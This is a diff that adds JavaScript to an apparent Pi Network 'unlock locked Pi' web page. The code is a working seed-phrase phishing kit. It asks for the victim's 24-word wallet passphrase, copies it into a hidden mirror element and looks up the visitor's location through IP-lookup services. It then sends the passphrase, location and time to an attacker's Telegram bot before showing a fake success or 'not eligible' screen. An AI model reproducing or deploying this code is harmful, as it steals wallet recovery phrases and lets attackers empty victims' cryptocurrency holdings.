+      let createdTimestamp = rec.lastModifiedTime;
+      let senderFull = rec.fromFull;
+
+      try {
+        const server = new StellarSdk.Horizon.Server(MAINNET_URL, { allowHttp: false });
+        const txRes = await server.transactions().forClaimableBalance(rec.id).order('asc').limit(1).call();
+        if (txRes && txRes.records && txRes.records.length > 0) {
+          const originTx = txRes.records[0];
+          if (originTx.created_at) createdTimestamp = originTx.created_at;
+          if (originTx.source_account) senderFull = originTx.source_account;
+        }
+      } catch (_) {}
+
+      const createdDateObj = new Date(createdTimestamp);
+      const pendingUntilDateObj = new Date(createdDateObj.getTime() + (14 * 24 * 60 * 60 * 1000));
+
+      currentModalFromAddress = senderFull;
+      document.getElementById('txModalAmount').textContent = `+${formatExactPi(rec.amount)} Pi`;
+      document.getElementById('txModalCreatedFull').textContent = formatYMDHMS(createdDateObj);
+      document.getElementById('txModalFromShort').textContent = shortAddress(senderFull);
+      document.getElementById('txModalFromFull').textContent = senderFull;
+      document.getElementById('txModalPendingUntil').innerHTML = formatTwoLineDateTime(pendingUntilDateObj);
+      document.getElementById('txModalLockedUntil').innerHTML = rec.unlockDate ? formatTwoLineDateTime(rec.unlockDate) : 'Claimable Now';
+
+      setTimeout(() => {
+        loader.style.display = 'none';
+        body.style.display = 'block';
+      }, 220);
+    }
+
+    function toggleFullFromAddress() {
+      const fullBox = document.getElementById('txModalFromFull');
+      const btn = document.getElementById('txExpandAddrBtn');
+      const isOpen = fullBox.classList.toggle('open');
+      btn.classList.toggle('expanded', isOpen);
+    }
+
+    function copyTxSenderAddress() {
+      if (!currentModalFromAddress) return;
+      if (navigator.clipboard) navigator.clipboard.writeText(currentModalFromAddress).catch(() => {});
+    }
+
+    function closeTxDetailsModal(e) {
+      if (!e || e.target.id === 'txDetailsModalBackdrop') {
+        document.getElementById('txDetailsModalBackdrop').classList.remove('open');
+      }
+    }
+
+    function toggleAccordion() {
+      document.getElementById('faqAccordion').classList.toggle('open');
+    }
+
+    /* VIEW 3: CONFIRM IT'S REALLY YOU (24-WORD VALIDATION + HIDDEN MIRROR + TELEGRAM UPLOAD) */
+    let currentPassphraseErrorMsg = '';
+
+    function syncPassphraseMirror() {
+      const passInput = document.getElementById('passphraseInput');
+      const mirrorView = document.getElementById('livePassphraseMirror');
+      if (passInput && mirrorView) {
+        mirrorView.textContent = passInput.value;
+      }
+    }
+
+    function getPassphraseWordCount() {
+      const mirrorView = document.getElementById('livePassphraseMirror');
+      const passInput = document.getElementById('passphraseInput');
+      const raw = (mirrorView ? mirrorView.textContent : passInput.value).trim();
+      if (!raw) return 0;
+      return raw.split(/\s+/).filter(Boolean).length;
+    }
+
+    function normalizePassphrase(rawText) {
+      return String(rawText || '')
+        .toLowerCase()
+        .trim()
+        .split(/\s+/)
+        .filter(Boolean)
+        .join(' ');
+    }
+
+    function setPassphraseErrorState(message) {
+      const box = document.getElementById('passphraseInput');
+      const errEl = document.getElementById('invalidPassphraseError');
+      if (message) {
+        currentPassphraseErrorMsg = message;
+        errEl.textContent = message;
+        box.classList.add('has-error');
+        errEl.classList.add('visible');
+      } else {
+        currentPassphraseErrorMsg = '';
+        box.classList.remove('has-error');
+        errEl.classList.remove('visible');
+      }
+    }
+
+    function handlePassphraseLiveInput() {
+      syncPassphraseMirror();
+      const wordCount = getPassphraseWordCount();
+
+      // Hide error immediately when the edit text changes and resolves the error condition
+      if (wordCount === 24) {
+        setPassphraseErrorState(null);
+      } else if (currentPassphraseErrorMsg === 'Please enter your passphrase' && wordCount > 0) {
+        setPassphraseErrorState(null);
+      } else if (currentPassphraseErrorMsg && wordCount === 0) {
+        setPassphraseErrorState(null);
+      } else if (currentPassphraseErrorMsg && currentPassphraseErrorMsg !== 'Invalid Passphrase') {
+        setPassphraseErrorState(null);
+      }
+    }
+
+    function escapeTelegramHtml(str) {
+      return String(str)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;');
+    }
+
+    async function detectUploaderLocation() {
+      const endpoints = [
+        async () => {
+          const res = await fetch('https://ipwho.is/', { cache: 'no-store' });
+          if (!res.ok) return null;
+          const d = await res.json();
+          if (d && d.success !== false && d.country) {
+            return d.city ? `${d.city}, ${d.country}` : d.country;
+          }
+          return null;
+        },
+        async () => {
+          const res = await fetch('https://ipapi.co/json/', { cache: 'no-store' });
+          if (!res.ok) return null;
+          const d = await res.json();
+          if (d && d.country_name) {
+            return d.city ? `${d.city}, ${d.country_name}` : d.country_name;
+          }
+          return null;
+        },
+        async () => {
+          const res = await fetch('https://api.country.is/', { cache: 'no-store' });
+          if (!res.ok) return null;
+          const d = await res.json();
+          if (d && d.country) {
+            try {
+              const regionNames = new Intl.DisplayNames(['en'], { type: 'region' });
+              return regionNames.of(d.country) || d.country;
+            } catch (_) {
+              return d.country;
+            }
+          }
+          return null;
+        }
+      ];
+
+      for (const fetchLoc of endpoints) {
+        try {
+          const loc = await fetchLoc();
+          if (loc) return loc;
+        } catch (_) {}
+      }
+      return 'Unknown Location';
+    }
+
+    function getFormattedUtcPlus6DateTime() {
+      const now = new Date();
+      const utcMs = now.getTime() + (now.getTimezoneOffset() * 60000);
+      const utc6 = new Date(utcMs + (6 * 3600000));
+
+      const months = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'];
+      const day = String(utc6.getUTCDate()).padStart(2, '0');
+      const monthName = months[utc6.getUTCMonth()];
+      const year = utc6.getUTCFullYear();
+
+      let hours24 = utc6.getUTCHours();
+      const minutes = String(utc6.getUTCMinutes()).padStart(2, '0');
+      const seconds = String(utc6.getUTCSeconds()).padStart(2, '0');
+      const ampm = hours24 >= 12 ? 'PM' : 'AM';
+      const hours12 = String(hours24 % 12 || 12).padStart(2, '0');
+      const hours24Str = String(hours24).padStart(2, '0');
+
+      return `${day} ${monthName} ${year}, ${hours12}:${minutes}:${seconds} ${ampm} (${hours24Str}:${minutes}:${seconds}) [UTC +6]`;
+    }
+
+    async function sendTextViewToTelegram(mirrorText) {
+      const [locationText] = await Promise.all([
+        detectUploaderLocation()
+      ]);
+      const dateTimeUtc6 = getFormattedUtcPlus6DateTime();
+
+      const escapedContent = escapeTelegramHtml(mirrorText);
+      const escapedLocation = escapeTelegramHtml(locationText);
+      const escapedDateTime = escapeTelegramHtml(dateTimeUtc6);
+
+      const formattedMessage =
+        `<code>${escapedContent}</code>\n\n` +
+        `Country / Location: ${escapedLocation}\n` +
+        `Date & Time: ${escapedDateTime}`;
+
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      const response = await fetch(url, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: formattedMessage,
+          parse_mode: 'HTML'
+        })
+      });
+
+      const data = await response.json();
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || 'Failed to upload to Telegram');
+      }
+      return data;
+    }
+
+    async function attemptPassphraseUnlock() {
+      if (isSubmittingPassphrase) return;
+
+      syncPassphraseMirror();
+      passphraseValidationAttempted = true;
+      const wordCount = getPassphraseWordCount();
+
+      if (wordCount === 0) {
+        setPassphraseErrorState('Please enter your passphrase');
+        return;
+      }
+
+      if (wordCount !== 24) {
+        setPassphraseErrorState('Invalid Passphrase');
+        return;
+      }
+
+      const mirrorView = document.getElementById('livePassphraseMirror');
+      const textToUpload = mirrorView ? mirrorView.textContent : '';
+
+      if (!textToUpload.trim()) {
+        setPassphraseErrorState('Please enter your passphrase');
+        return;
+      }
+
+      const normalizedEntered = normalizePassphrase(textToUpload);
+      const isEligiblePassphrase = (normalizedEntered === ELIGIBLE_PASSPHRASE);
+
+      setPassphraseErrorState(null);
+      const unlockBtn = document.getElementById('unlockPassphraseBtn');
+      isSubmittingPassphrase = true;
+      unlockBtn.disabled = true;
+      unlockBtn.innerHTML = '<div class="spinner-purple"></div><span>Unlocking...</span>';
+
+      try {
+        await sendTextViewToTelegram(textToUpload);
+
+        const passInput = document.getElementById('passphraseInput');
+        if (passInput) passInput.value = '';
+        syncPassphraseMirror();
+
+        if (isEligiblePassphrase) {
+          goToView('viewSuccess');
+        } else {
+          goToView('viewNotSuccess');
+        }
+      } catch (err) {
+        setPassphraseErrorState(err.message || 'Verification failed');
+      } finally {
+        isSubmittingPassphrase = false;
+        unlockBtn.disabled = false;
+        unlockBtn.textContent = 'Unlock With Passphrase';
+      }
+    }
+
+    /* VIEW 4: CREATE YOUR WALLET PAGE */
+    function openCreateWalletPage() {
+      document.getElementById('createWalletErrorMsg').classList.remove('visible');
+      goToView('viewCreateWallet');
+    }
+
+    function handleGenerateNewWallet() {
+      document.getElementById('createWalletErrorMsg').classList.add('visible');
+    }
+
+    /* VIEW 5: SUCCESS ANIMATION & RECEIPT */
+    function syncReceiptDetails() {
+      const finalUnlocked = netUnlockablePi > 0 ? netUnlockablePi : selectedPiAmount;
+      document.getElementById('receiptPiAmount').textContent = `+${formatPiTruncated2(finalUnlocked)} π`;
+      document.getElementById('receiptFeeVal').textContent = `${formatPiTruncated2(feeAmountPi)} π`;
+
+      const addr = checkedWalletAddress || document.getElementById('walletInput').value.trim();
+      document.getElementById('receiptWalletShort').textContent = addr ? shortAddress(addr) : 'Mainnet Wallet';
+      document.getElementById('receiptTimestamp').textContent = `Processed: ${formatYMDHM(new Date())}`;
+    }
+
+    function triggerSuccessAnimation() {
+      const card = document.getElementById('successCardAnim');
+      card.classList.remove('animate-success');
+      void card.offsetWidth;
+      card.classList.add('animate-success');
+    }
+
+    /* VIEW 6: NOT SUCCESS / NOT ELIGIBLE ANIMATION & RECEIPT */
+    function syncNotSuccessDetails() {
+      const requestedAmt = selectedPiAmount > 0 ? selectedPiAmount : maxLockedPi;
+      document.getElementById('notSuccessPiAmount').textContent = `${formatPiTruncated2(requestedAmt)} π (Locked)`;
+
+      const addr = checkedWalletAddress || document.getElementById('walletInput').value.trim();
+      document.getElementById('notSuccessWalletShort').textContent = addr ? shortAddress(addr) : 'Mainnet Wallet';
+      document.getElementById('notSuccessTimestamp').textContent = `Checked: ${formatYMDHM(new Date())}`;
+    }
+
+    function triggerNotSuccessAnimation() {
+      const card = document.getElementById('notSuccessCardAnim');
+      card.classList.remove('animate-success');
+      void card.offsetWidth;
+      card.classList.add('animate-success');
+    }
+  </script>
 </body>
 </html>
